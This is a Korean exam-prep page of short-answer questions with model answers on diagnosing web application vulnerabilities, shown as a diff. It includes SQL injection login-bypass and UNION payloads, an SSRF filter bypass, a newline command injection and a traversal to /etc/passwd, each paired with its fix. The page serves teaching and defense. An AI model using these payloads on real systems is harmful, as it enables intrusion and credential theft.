@@ -1,0 +1,815 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>웹 애플리케이션 취약점 진단 — 문제편 — 정보보안기사 실기편</title>
+<link rel="stylesheet" href="../../assets/style.css">
+</head>
+<body>
+
+<p class="book-head">실기편 · PART 3 애플리케이션 · K11</p>
+<h1>웹 애플리케이션 취약점 진단 — 문제편</h1>
+<p class="lead">단답형 24문제, 서술형 8문제, 실무형 6문제. 모든 문제는 요청·응답, 코드, 설정, 로그 가운데 하나를 근거로 판단하게 했다. 해설의 절 번호는 <a href="../concepts/k11-web-app-vuln.html">개념(실습)편 K11</a>의 절이다. 단답형은 인정 답안을, 서술형·실무형은 채점 포인트별 배점을 함께 적었다. 배점은 실제 시험처럼 단답형 3점, 서술형 12점, 실무형 16점이며 문항 머리에 적었다.</p>
+
+<nav class="toc">
+<strong>구성</strong>
+<ol>
+<li><a href="#short">단답형 (01~24)</a></li>
+<li><a href="#essay">서술형 (25~32)</a></li>
+<li><a href="#practice">실무형 (33~38)</a></li>
+<li><a href="#answers">빠른 정답표</a></li>
+</ol>
+</nav>
+
+<!-- ====================================================== 단답형 -->
+<h2 id="short">단답형</h2>
+
+<section class="q" id="q01">
+  <div class="q-head"><span class="q-no">01</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">코드 판독</span><span class="tag">난이도 하</span></div>
+  <p class="q-body">다음은 매장 목록 기능의 서버 코드다(주석의 설명은 사실이다). 물음에 답하시오.</p>
+  <pre><code>1  String sort   = request.getParameter("sort");
+2  String region = request.getHeader("X-Region");
+3  String lang   = readCookie(request, "lang");        // 요청의 쿠키 값을 읽는 사용자 함수
+4  String base   = appConfig.get("msg.dir");           // 서버의 설정 파일에서 읽은 값
+5  Properties msg = load(new File(base + "/" + lang + ".properties"));
+6  ResultSet rs = st.executeQuery("SELECT * FROM store WHERE region = '" + region + "' ORDER BY " + sort);</code></pre>
+  <div class="q-box">
+  <p>㉠ 공격자가 값을 정할 수 있는 입력을 읽은 줄의 번호를 모두 쓰시오.</p>
+  <p>㉡ 5·6행처럼 입력이 도착했을 때 데이터가 아닌 경로·문법으로 해석되어 위험해지는 처리를 이 장에서 부르는 말을 쓰시오.</p>
+  <p>㉢ 입력의 출처에서 ㉡까지 검증이나 구조 분리 없이 값이 흐르는 경로를 추적하는 분석의 이름을 쓰시오.</p>
+  </div>
+  <div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ㉠ 1, 2, 3 ㉡ 싱크(Sink) ㉢ 오염 분석(Taint Analysis)</p>
+    <p>인정 답안: ㉢ 테인트 분석. ㉡에 "소스"는 오답(소스는 입력의 출처다).</p>
+    <p>채점 기준: 각 1점, 총 3점. ㉠은 세 줄을 모두 쓰고 4행을 넣지 않아야 1점이다. 세 줄 가운데 둘만 쓰면 0.5점, 4행을 넣으면 0점.</p>
+    <p>해설: 소스(Source)는 공격자가 값을 정할 수 있는 입력의 출처다. URL 파라미터(1행)만이 아니라 요청 헤더(2행)와 쿠키(3행)도 클라이언트가 마음대로 정하므로 입력점이다. 4행은 서버의 설정 파일 값이라 요청으로는 바꿀 수 없다. 싱크는 5행의 파일 열기(<code>lang</code>에 <code>../</code>를 넣으면 경로 조작[Path Traversal])와 6행의 SQL 실행(<code>region</code>은 따옴표 안, <code>sort</code>는 ORDER BY 자리라 SQL 인젝션[SQL Injection])이다. 대응은 6행의 <code>region</code>을 <code>?</code>로 바인딩(Binding)하고, 바인딩할 수 없는 <code>sort</code>와 파일 이름에 쓰는 <code>lang</code>은 서버가 정한 허용 목록(Allowlist) 안의 값만 받는 것이다(개념편 1절, 그림 K11-1).</p>
+  </details>
+</section>
+
+<section class="q" id="q02">
+  <div class="q-head"><span class="q-no">02</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">응답 비교</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+  <p class="q-body">진단자가 게시판 목록 페이지의 분류 파라미터 <code>cat</code>에 아래 네 요청을 보내 결과를 얻었다(값은 URL 디코딩한 모양). 이 결과로 판단할 수 있는 취약점의 이름(㉠)과, 서버가 오류 문구를 화면에 전혀 보여 주지 않더라도 셋째·넷째 줄의 차이만으로 데이터를 한 글자씩 알아내는 기법의 이름(㉡)을 쓰시오.</p>
+  <div class="q-box">
+  <table>
+  <thead><tr><th>요청 /board/list?cat=…</th><th>상태</th><th>길이(바이트)</th><th>화면</th></tr></thead>
+  <tbody>
+  <tr><td><code>notice</code></td><td>200</td><td>8,342</td><td>공지 글 목록</td></tr>
+  <tr><td><code>notice'</code></td><td>500</td><td>1,288</td><td>DB 오류 문구</td></tr>
+  <tr><td><code>notice' AND 'a'='a</code></td><td>200</td><td>8,342</td><td>공지 글 목록</td></tr>
+  <tr><td><code>notice' AND 'a'='b</code></td><td>200</td><td>2,016</td><td>"글이 없습니다"</td></tr>
+  </tbody>
+  </table>
+  </div>
+  <div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ㉠ SQL 인젝션 ㉡ 블라인드 SQL 인젝션(Blind SQL Injection, 불리언 기반·참거짓 기반)</p>
+    <p>인정 답안: ㉠ SQL 삽입, SQL Injection ㉡ Boolean-based Blind SQL Injection, 추론형 SQL 인젝션. ㉡에 "블라인드"만 쓴 경우도 인정한다. "시간 기반"은 응답 시간이 근거일 때의 이름이므로 오답이다.</p>
+    <p>채점 기준: ㉠·㉡ 각 1.5점.</p>
+    <p>해설: <code>cat</code>은 값이 작은따옴표로 감싸이는 문자형 파라미터다. 그래서 진단자는 따옴표 짝을 맞춘 입력을 썼고, 셋째 줄은 <code>WHERE cat = 'notice' AND 'a'='a'</code>, 넷째 줄은 <code>… AND 'a'='b'</code>로 완성된다. SQL 인젝션(SQL Injection)의 결정적 근거는 둘째 줄의 오류보다 이 두 줄이다. 입력한 조건이 질의에서 평가되어 응답 길이가 갈렸다. 양호한 서버라면 세 변조 요청이 모두 같은 "잘못된 분류" 처리로 끝난다. 오류 표시를 막아도 이 차이는 남으므로, 참·거짓 질문을 반복해 데이터를 복원하는 블라인드 SQL 인젝션(Blind SQL Injection)이 가능하다(개념편 2절, 그림 K11-3).</p>
+  </details>
+</section>
+
+<section class="q" id="q03">
+  <div class="q-head"><span class="q-no">03</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">SQL 인젝션</span><span class="tag">난이도 중</span></div>
+  <p class="q-body">다음은 MyBatis 매퍼 XML의 일부다. SQL 인젝션에 취약한 표기를 찾아 쓰고, 값을 안전하게 바인딩하려면 그 표기를 무엇으로 바꾸어야 하는지 쓰시오.</p>
+  <pre><code>&lt;select id="findMember" resultType="Member"&gt;
+  SELECT * FROM member WHERE user_id = '${userId}'
+&lt;/select&gt;</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> 취약 표기: <code>${userId}</code> → 바꿀 표기: <code>#{userId}</code> (작은따옴표도 함께 지운다)</p>
+    <p>인정 답안: "<code>${}</code>를 <code>#{}</code>로". 따옴표 제거를 쓰지 않아도 정답으로 하되, <code>'#{userId}'</code>처럼 따옴표를 남기면 감점(따옴표 안의 <code>?</code>는 문자열 리터럴이 되어 바인딩[Binding]되지 않는다).</p>
+    <p>채점 기준: 취약 표기 1.5점, 바꿀 표기 1.5점.</p>
+    <p>해설: MyBatis의 <code>${}</code>는 값을 SQL 문장에 문자열 그대로 끼워 넣고, <code>#{}</code>는 Prepared Statement(매개변수화 쿼리)의 <code>?</code> 자리에 값으로 묶는다. 컬럼 이름·정렬 방향처럼 바인딩할 수 없는 자리에 <code>${}</code>를 써야 한다면 서버 코드에서 허용 목록(Allowlist)으로 값을 정한다(개념편 2절).</p>
+  </details>
+</section>
+
+<section class="q" id="q04">
+  <div class="q-head"><span class="q-no">04</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">SQL 인젝션</span><span class="tag">난이도 하</span></div>
+  <p class="q-body">다음 자바 코드의 빈칸 ㉠·㉡에 들어갈 말을 쓰시오. 이 코드는 SQL 문장의 구조를 먼저 확정하고 입력은 나중에 값으로만 묶는다.</p>
+  <pre><code>String sql = "SELECT * FROM member WHERE user_id = ( ㉡ )";
+PreparedStatement ps = conn.( ㉠ )(sql);
+ps.setString(1, request.getParameter("id"));
+ResultSet rs = ps.executeQuery();</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ㉠ prepareStatement ㉡ ? (물음표, 따옴표 없이)</p>
+    <p>인정 답안: ㉡ "물음표", "자리표시자 ?", "바인드 변수 자리". ㉡에 <code>'?'</code>처럼 따옴표를 붙이면 오답.</p>
+    <p>채점 기준: 각 1.5점. ㉠은 대소문자까지 맞아야 한다(<code>prepareStatement</code>, 클래스 이름 <code>PreparedStatement</code>와 다르다).</p>
+    <p>해설: <code>prepareStatement(sql)</code> 시점에 구조가 드라이버(또는 DB)에 전달되어 확정되고, <code>setString</code>은 값을 문자열 데이터로만 묶는다. 입력에 작은따옴표가 있어도 문법이 되지 못한다.</p>
+  </details>
+</section>
+
+<section class="q" id="q05">
+  <div class="q-head"><span class="q-no">05</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">SQL 인젝션</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+  <p class="q-body">(가)는 로그인 처리에 쓰인 질의 템플릿이고, (나)는 같은 서비스의 게시판 조회 페이지에 남은 접근 로그다(DBMS는 MySQL). 물음에 답하시오.</p>
+  <pre><code>(가) SELECT * FROM member WHERE user_id = '[아이디]' AND user_pw = '[비밀번호]'
+     아이디 칸에 admin'--␣(하이픈 둘 뒤에 공백 한 칸), 비밀번호 칸에 1234를 넣자 admin 계정으로 로그인되었다.
+
+(나) 1 "GET /board/view?no=7%20ORDER%20BY%204 HTTP/1.1" 500 1391
+     2 "GET /board/view?no=7%20ORDER%20BY%203 HTTP/1.1" 200 6204
+     3 "GET /board/view?no=-1%20UNION%20SELECT%201,user_id,user_pw%20FROM%20member HTTP/1.1" 200 9877</code></pre>
+  <div class="q-box">
+  <p>㉠ (가)에서 입력이 들어간 뒤 주석이 되어 효력을 잃은 조건을 완성된 질의의 글자 그대로 쓰시오.</p>
+  <p>㉡ (나)의 1·2행으로 알아낸 원래 질의의 결과 컬럼 수를 쓰시오.</p>
+  <p>㉢ (나)의 3행에 쓰인 SQL 인젝션 기법의 이름을 쓰시오.</p>
+  </div>
+  <div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ㉠ <code>AND user_pw = '1234'</code> ㉡ 3 ㉢ UNION 기반 SQL 인젝션</p>
+    <p>인정 답안: ㉠ "비밀번호 조건(<code>AND user_pw = '1234'</code>)", 끝의 작은따옴표까지 포함한 <code>' AND user_pw = '1234'</code> ㉢ UNION-based SQL Injection, UNION SELECT 공격, 인밴드(In-band) SQL 인젝션 중 UNION 기법.</p>
+    <p>채점 기준: 각 1점, 총 3점. ㉠에 "비밀번호 조건"만 쓰고 질의 조각을 쓰지 않으면 0.5점. ㉢에 "SQL 인젝션"만 쓰면 0점(기법 이름을 물었다).</p>
+    <p>해설: (가)를 템플릿에 끼우면 <code>WHERE user_id = 'admin'-- ' AND user_pw = '1234'</code>가 된다. 입력의 작은따옴표가 개발자가 연 문자열을 닫고, MySQL에서 <code>--</code> 뒤에 공백이 오면 그 뒤 줄 끝까지가 주석이므로 비밀번호 조건이 사라져 아이디만 맞으면 로그인된다. 이것이 인증 우회(Authentication Bypass)다. (나)의 <code>%20</code>은 공백이다. 1행 <code>ORDER BY 4</code>가 500, 2행 <code>ORDER BY 3</code>이 200이므로 결과 컬럼은 3개다. UNION의 두 SELECT는 컬럼 수가 같아야 하므로 3행은 <code>1</code>을 채워 넣어 셋을 맞췄고, 원래 결과가 없도록 <code>no=-1</code>을 주어 회원 아이디·비밀번호가 게시글 화면 칸에 찍히게 했다. 응답 크기가 2행보다 크게 늘어 성공이 의심된다(개념편 2절 "판독: 입력을 끼워 완성된 질의로 읽는다"). 대책은 두 경우 모두 Prepared Statement다.</p>
+  </details>
+</section>
+
+<section class="q" id="q06">
+  <div class="q-head"><span class="q-no">06</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">응답 분석</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+  <p class="q-body">게시판 검색 파라미터 <code>keyword</code>에 표식 <code>kx3v"'&lt;&gt;</code>를 넣어 보낸 응답의 일부다. 첫 줄과 둘째 줄 가운데 취약한 줄의 번호(㉠)와, 이 취약점의 유형 이름(㉡)을 쓰시오. 검색어는 저장되지 않고 이 응답에만 나타난다.</p>
+  <pre><code>1  &lt;h3&gt;"kx3v"'&lt;&gt;" 검색 결과 0건&lt;/h3&gt;
+2  &lt;input type="text" name="keyword" value="kx3v&amp;quot;&amp;#39;&amp;lt;&amp;gt;"&gt;</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ㉠ 1 ㉡ 반사형 XSS</p>
+    <p>인정 답안: ㉡ 반사형 크로스 사이트 스크립팅, Reflected XSS, 비지속형 XSS. "XSS"만 쓰면 부분 점수(1점).</p>
+    <p>채점 기준: ㉠ 1점, ㉡ 2점.</p>
+    <p>해설: 1행은 HTML 본문 문맥이다. 이 문맥에서 따옴표는 해가 없지만 <code>&lt;</code>·<code>&gt;</code>가 인코딩되지 않고 그대로 나왔으므로 <code>&lt;script&gt;</code>나 이벤트 처리기를 단 <code>&lt;img&gt;</code> 같은 새 태그를 끼워 넣을 수 있다. 2행은 속성 값 문맥이지만 표식의 네 특수문자가 모두 엔티티로 바뀌어 양호하다. "속성 값 쪽이 위험하다"는 짐작이 아니라 자리마다 어떤 문자가 살아 나왔는지로 판정한다. 요청의 입력이 같은 응답에 바로 반사되므로 반사형 XSS(Reflected XSS)다. 한 곳이라도 살아 나오면 그 파라미터는 취약이다(개념편 3절, 그림 K11-6과 문맥별 인코딩 표).</p>
+  </details>
+</section>
+
+<section class="q" id="q07">
+  <div class="q-head"><span class="q-no">07</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">스크립트 진단</span><span class="tag">난이도 상</span></div>
+  <p class="q-body">공지 화면은 <code>/notice#tab=이벤트</code>처럼 주소의 <code>#</code> 뒤 값으로 제목을 바꾼다. 다음 코드에 있는 취약점의 유형 이름(㉠)을 쓰고, 5행에서 <code>innerHTML</code> 대신 써야 할 속성(㉡)을 쓰시오.</p>
+  <pre><code>1  &lt;h3 id="title"&gt;&lt;/h3&gt;
+2  &lt;script&gt;
+3    var tab = new URLSearchParams(location.hash.slice(1)).get("tab") || "전체";
+4    var el = document.getElementById("title");
+5    el.innerHTML = tab + " 공지 목록";
+6  &lt;/script&gt;</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ㉠ DOM 기반 XSS ㉡ textContent</p>
+    <p>인정 답안: ㉠ DOM-based XSS, DOM XSS ㉡ <code>innerText</code>도 인정(텍스트로만 넣는다는 점이 같다).</p>
+    <p>채점 기준: 각 1.5점. ㉠에 "반사형"을 쓰면 오답.</p>
+    <p>해설: 소스는 3행의 <code>location.hash</code>(<code>URLSearchParams</code>가 퍼센트 인코딩까지 풀어 준다), 싱크는 5행의 <code>innerHTML</code>이며 서버 코드는 관여하지 않는다. <code>#</code> 뒤의 조각은 브라우저가 서버로 보내지 않으므로 서버 접근 로그(Access Log)나 서버 측 웹 방화벽(WAF, Web Application Firewall)에는 <code>/notice</code>만 남고 공격 문자열은 남지 않는다. 이것이 DOM 기반 XSS(DOM-based XSS)를 반사형과 구별하는 근거다(개념편 3절).</p>
+  </details>
+</section>
+
+<section class="q" id="q08">
+  <div class="q-head"><span class="q-no">08</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">XSS</span><span class="tag">난이도 하</span></div>
+  <p class="q-body">다음 PHP 코드에서 작은따옴표까지 HTML 엔티티로 바꾸도록 빈칸에 넣을 플래그 상수를 쓰시오.</p>
+  <pre><code>&lt;input name="q" value='&lt;?= htmlspecialchars($_GET['q'], (    ), 'UTF-8') ?&gt;'&gt;</code></pre>
+  <div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ENT_QUOTES</p>
+    <p>인정 답안: <code>ENT_QUOTES | ENT_SUBSTITUTE</code> 등 ENT_QUOTES를 포함한 조합.</p>
+    <p>채점 기준: 상수 이름이 정확해야 3점. "따옴표 인코딩 옵션"처럼 설명만 쓰면 1점.</p>
+    <p>해설: 이 코드는 속성 값을 작은따옴표로 감쌌으므로 작은따옴표를 인코딩하지 않으면 입력이 속성을 닫는다. <code>ENT_QUOTES</code>는 큰따옴표와 작은따옴표를 모두 바꾼다. PHP 8.1부터는 기본 플래그에 포함되지만, 버전에 기대지 않고 명시하는 것이 안전한 답이다.</p>
+  </details>
+</section>
+
+<section class="q" id="q09">
+  <div class="q-head"><span class="q-no">09</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">세션</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
+  <p class="q-body">다음 응답 헤더의 빈칸 ㉠·㉡에 들어갈 쿠키 속성을 쓰시오. ㉠은 HTTPS 연결에서만 쿠키를 보내게 하고, ㉡은 스크립트가 <code>document.cookie</code>로 쿠키를 읽지 못하게 한다.</p>
+  <pre><code>Set-Cookie: JSESSIONID=9D41E7A2C08B5F36E1D4A7C29B0F6E13; Path=/; ( ㉠ ); ( ㉡ ); SameSite=Lax</code></pre>
+  <div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ㉠ Secure ㉡ HttpOnly</p>
+    <p>채점 기준: 각 1.5점. 철자가 틀리면(HTTPOnly 정도의 대소문자 차이는 인정) 해당 칸 0점.</p>
+    <p>해설: Secure 속성(Secure Attribute)이 없으면 평문 HTTP(HyperText Transfer Protocol) 요청 하나로 세션 ID가 도청된다. HttpOnly는 XSS를 막는 것이 아니라 XSS가 일어났을 때 세션 쿠키(Session Cookie) 탈취 하나를 막는다(개념편 11절).</p>
+  </details>
+</section>
+
+<section class="q" id="q10">
+  <div class="q-head"><span class="q-no">10</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">요청 분석</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+  <p class="q-body">쇼핑몰에 로그인해 둔 사용자가 다른 탭에서 블로그 글 하나를 열었을 뿐인데 아래 요청이 전송되어 회원 이메일이 바뀌었다. 이후 공격자는 바뀐 이메일로 비밀번호 재설정을 받아 계정을 가로챘다. 취약점의 이름(㉠)과, 서버가 요청마다 확인해야 할 가장 대표적인 대책(㉡)을 쓰시오.</p>
+  <pre><code>POST /member/updateEmail.do HTTP/1.1
+Host: mall.example.com
+Origin: https://blog.example.org
+Cookie: SESSIONID=b81f0c3e6a2d47d995e0f1a7c4b2d860
+Content-Type: application/x-www-form-urlencoded
+
+email=collector%40example.org&amp;mailing=N
+
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=UTF-8
+
+… 이메일 주소가 변경되었습니다 …</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ㉠ 사이트 간 요청 위조(CSRF, Cross-Site Request Forgery) ㉡ 예측 불가능한 CSRF 토큰(CSRF Token) 검증</p>
+    <p>인정 답안: ㉠ 크로스사이트 요청 위조(2026판 기반시설 가이드와 KISA[Korea Internet &amp; Security Agency] 보안약점[Weakness]의 항목명), 크로스사이트 리퀘스트 변조(옛 판 기준 교재에서 쓰는 이름), Cross-Site Request Forgery ㉡ "세션별 난수 토큰을 폼에 넣고 서버에서 비교", "동기화 토큰". 재인증(현재 비밀번호 확인)은 ㉡의 부분 점수(0.5점).</p>
+    <p>채점 기준: 각 1.5점. ㉡에 HttpOnly, HTTPS(HTTP over TLS[Transport Layer Security]), POST 사용을 쓰면 0점.</p>
+    <p>해설: CSRF의 근거는 세 가지다. 다른 출처(<code>Origin: https://blog.example.org</code>)에서 시작한 요청인데, 인증 수단은 쿠키뿐이고, 본문의 모든 값(새 이메일, 수신 동의)을 공격자가 미리 정할 수 있는데도 처리되었다. 공격자는 응답을 볼 필요가 없다. 바뀐 이메일 하나로 다음 단계(비밀번호 재설정)가 열린다. CSRF 토큰은 동일 출처 정책(SOP, Same-Origin Policy) 때문에 공격자가 읽을 수 없는 값이므로 위조 요청을 가려낸다(개념편 4절, 그림 K11-9).</p>
+  </details>
+</section>
+
+<section class="q" id="q11">
+  <div class="q-head"><span class="q-no">11</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">CSRF</span><span class="tag">난이도 하</span></div>
+  <p class="q-body">쿠키의 SameSite 속성값 가운데, 다른 사이트에서 시작한 요청에는 링크를 눌러 이동하는 최상위 GET 요청까지 포함해 쿠키를 전혀 싣지 않는 값을 쓰시오.</p>
+  <div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> Strict</p>
+    <p>채점 기준: 정확한 값이면 3점(부분 점수 없음). Lax는 오답(최상위 GET 이동에는 쿠키를 싣는다), None은 오답(모든 교차 사이트 요청에 싣는다. Secure와 함께 써야 한다).</p>
+    <p>해설: SameSite는 CSRF를 완화하는 보조 대책이다. 같은 사이트의 다른 하위 도메인에서 오는 요청은 막지 못하므로 토큰 검증을 대신하지 않는다.</p>
+  </details>
+</section>
+
+<section class="q" id="q12">
+  <div class="q-head"><span class="q-no">12</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">요청 분석</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+  <p class="q-body">상품 이미지를 URL로 가져와 등록하는 기능에 아래 요청을 보내자, 오류 응답 안에 <code>green open member_v2 …</code>, <code>green open orders_2026 …</code> 같은 줄이 담겨 돌아왔다(검색 서버 Elasticsearch의 색인 목록 형식). 취약점의 이름을 쓰시오.</p>
+  <pre><code>POST /api/import-image HTTP/1.1
+Host: shop.example.com
+Content-Type: application/x-www-form-urlencoded
+
+imageUrl=http%3A%2F%2F172.16.5.21%3A9200%2F_cat%2Findices
+
+HTTP/1.1 422 Unprocessable Entity
+Content-Type: application/json
+
+{"error":"이미지 형식이 아닙니다","preview":"green open member_v2 …\ngreen open orders_2026 …"}</code></pre>
+  <div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> 서버 측 요청 위조(SSRF, Server-Side Request Forgery)</p>
+    <p>인정 답안: Server-Side Request Forgery, 서버사이드 요청 위조(2026판 기반시설 가이드·KISA 보안약점 항목명).</p>
+    <p>채점 기준: 이름이 맞으면 3점(부분 점수 없음). CSRF는 오답.</p>
+    <p>해설: 디코딩하면 <code>imageUrl=http://172.16.5.21:9200/_cat/indices</code>다. 172.16.5.21은 사설 대역(172.16.0.0/12) 주소라 인터넷에서는 닿을 수 없지만, 같은 내부망에 있는 웹 서버는 접근할 수 있다. 응답의 오류 문구 안에 그 내부 서비스의 색인 목록이 들어 있다는 것은 서버가 사용자가 준 URL로 실제로 요청을 보내고 받은 내용을 돌려주었다는 증거다. "이미지 형식이 아니다"라는 오류가 났다고 양호가 아니다. 판정 기준은 요청이 내부로 나갔는가다(개념편 5절, 그림 K11-10).</p>
+  </details>
+</section>
+
+<section class="q" id="q13">
+  <div class="q-head"><span class="q-no">13</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">필터 우회</span><span class="tag">난이도 상</span></div>
+  <p class="q-body">SSRF를 막으려고 URL의 호스트 부분이 점으로 구분된 내부 주소(<code>127.…</code>, <code>10.…</code> 등)이거나 <code>localhost</code>이면 거부하도록 만든 필터가 <code>url=http://3232238100:8080/actuator/env</code> 요청은 통과시켰다. 이 URL의 호스트가 가리키는 IPv4 주소를 점 표기로 쓰시오.</p>
+  <div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> 192.168.10.20</p>
+    <p>채점 기준: 정확한 주소면 3점(부분 점수 없음). 계산 과정은 채점하지 않는다.</p>
+    <p>해설: 32비트 주소를 10진수 하나로 적은 것이다. 2<sup>24</sup> = 16,777,216으로 나누면 몫 192, 나머지 11,012,628이다. 이것을 2<sup>16</sup> = 65,536으로 나누면 몫 168, 나머지 2,580이고, 256으로 나누면 몫 10, 나머지 20이다. 그래서 192.168.10.20(16진수로는 0xc0a80a14)이며 사설 대역(192.168.0.0/16) 주소다. 문자열 차단 목록(Denylist)은 이런 다른 표기, 리다이렉트, 내부 IP로 해석되는 도메인으로 우회되므로, 판단은 해석된 IP로 하고 근본적으로는 요청 대상 허용 목록(Allowlist)을 쓴다(개념편 5절의 시험 입력 표).</p>
+  </details>
+</section>
+
+<section class="q" id="q14">
+  <div class="q-head"><span class="q-no">14</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">요청 분석</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+  <p class="q-body">관리 화면의 도메인 조회 기능은 입력에서 <code>;</code>, <code>|</code>, <code>&amp;</code>를 지우는 필터를 거친 뒤 <code>nslookup</code>을 셸로 실행한다. 아래 요청의 응답 끝에 <code>uid=1001(tomcat) gid=1001(tomcat) groups=1001(tomcat)</code>가 출력되었다. 취약점의 이름(㉠)과, URL 디코딩했을 때 <code>%0A</code>가 나타내는 문자(㉡)를 쓰시오.</p>
+  <pre><code>GET /admin/dnscheck.jsp?host=example.com%0Aid HTTP/1.1</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ㉠ OS 명령 실행(운영체제 명령어 삽입) ㉡ 줄바꿈 문자(LF, 새 줄)</p>
+    <p>인정 답안: ㉠ 명령 삽입(OS Command Injection), 운영체제 명령 실행, 명령어 인젝션 ㉡ 개행 문자, 라인 피드, <code>\n</code>.</p>
+    <p>채점 기준: 각 1.5점. ㉡에 "공백"·"널 문자"는 0점.</p>
+    <p>해설: 명령 삽입(OS Command Injection)이다. 셸은 줄바꿈을 명령 구분자로 보므로 <code>nslookup example.com</code> 다음 줄의 <code>id</code>가 두 번째 명령으로 웹 서버 계정(<code>tomcat</code>) 권한으로 실행되었다. 필터가 지운 세 문자에 줄바꿈이 없어서 우회된 것이며, 이것이 메타문자 필터링이 보완책에 그치는 이유다. 근본 대책은 셸을 거치지 않는 호출(인자 배열)과 허용 목록 검증이다. 결과가 화면에 나오지 않는 기능이라면 지연 명령으로 응답 시간 차이를 본다(개념편 6절, 메타문자 표).</p>
+  </details>
+</section>
+
+<section class="q" id="q15">
+  <div class="q-head"><span class="q-no">15</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">명령 실행</span><span class="tag">난이도 하</span></div>
+  <p class="q-body">PHP에서 외부 명령에 사용자 입력 하나를 넘길 때, 그 값을 작은따옴표로 감싸 셸이 하나의 인자로만 해석하게 만드는 함수 이름을 쓰시오.</p>
+  <div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> escapeshellarg</p>
+    <p>채점 기준: 함수 이름이 정확해야 3점(부분 점수 없음). <code>escapeshellcmd</code>는 오답.</p>
+    <p>해설: <code>escapeshellcmd</code>는 명령 문자열 전체에서 메타문자를 무력화할 뿐이어서, 입력이 <code>-</code>로 시작해 옵션으로 해석되는 인자 삽입(Argument Injection)을 막지 못한다. 값 하나는 <code>escapeshellarg</code>로 감싼다. 더 좋은 대책은 외부 명령을 부르지 않고 언어 라이브러리 함수를 쓰는 것이다(개념편 6절 심화).</p>
+  </details>
+</section>
+
+<section class="q" id="q16">
+  <div class="q-head"><span class="q-no">16</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">경로 조작</span><span class="tag">난이도 상</span></div>
+  <p class="q-body">다운로드 기능이 입력값을 처음부터 끝까지 한 차례 훑어 <code>../</code>를 모두 지우되, 지운 결과를 다시 검사하지는 않는 필터를 쓴다. 입력 <code>....//....//etc/passwd</code>가 필터를 거친 뒤의 문자열을 쓰시오.</p>
+  <div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span> ../../etc/passwd</p>
+    <p>채점 기준: 정확한 문자열이면 3점(부분 점수 없음).</p>
+    <p>해설: <code>....//</code>의 가운데에 있는 <code>../</code>(3~5번째 글자)를 지우면 앞의 <code>..</code>과 뒤의 <code>/</code>가 붙어 다시 <code>../</code>가 된다. 그래서 제거 필터는 경로 조작(Path Traversal) 대책이 되지 못한다. 대책은 파일을 식별 번호로 지정하거나, 정규화(Canonicalization)한 실제 경로가 기준 디렉터리 안인지 검사하는 것이다(개념편 8절).</p>
